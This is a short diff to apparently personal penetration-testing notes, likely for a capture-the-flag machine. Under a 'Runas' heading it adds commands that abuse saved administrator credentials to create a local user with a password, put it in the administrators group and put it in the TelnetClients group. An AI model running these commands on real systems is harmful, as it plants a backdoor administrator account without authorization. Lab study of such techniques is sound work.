@@ -11,3 +11,6 @@
 
 Runas
 * Run as admin: `runas /user:administrator /savecred c:\Users\security\shell.bat`
+* `runas /user:ACCESS\Administrator /savecred "net user /add manolo Caca123"`
+* `runas /user:ACCESS\Administrator /savecred "net localgroup administrators manolo /add"`
+* `runas /user:ACCESS\Administrator /savecred "net localgroup TelnetClients manolo /add"`
